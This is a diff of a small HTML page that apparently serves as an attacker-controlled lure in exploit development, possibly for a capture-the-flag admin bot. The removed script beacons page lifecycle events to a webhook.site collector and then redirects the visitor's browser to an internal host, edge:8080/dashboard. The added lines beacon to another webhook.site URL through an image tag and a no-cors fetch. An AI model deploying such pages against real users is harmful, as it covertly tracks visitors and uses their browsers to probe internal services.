@@ -1,17 +1,2 @@
-<!doctype html><meta charset="utf-8">
-<body>
-<script>
-const W="https://webhook.site/4870c85a-b9e2-4532-ac83-8c07bae03b80/";
-addEventListener("pageshow", e => {
-  new Image().src = W + "?evt=pageshow&persisted=" + e.persisted;
-});
-addEventListener("pagehide", e => {
-  new Image().src = W + "?evt=pagehide&persisted=" + e.persisted;
-});
-// navigate forward; the edge dashboard page will sit, then we rely on
-// the browser's own history. We trigger back via a popup-free timer that
-// survives by navigating to a data: URL we control instead of edge first.
-new Image().src = W + "?evt=load";
-setTimeout(() => { location.href = "http://edge:8080/dashboard"; }, 2000);
-</script>
-</body>
+<img src="https://webhook.site/f470ba32-6ffb-4db0-9ace-59af48f76b93?t=img" width="1" height="1">
+<script>fetch("https://webhook.site/f470ba32-6ffb-4db0-9ace-59af48f76b93?t=js",{mode:"no-cors"})</script>
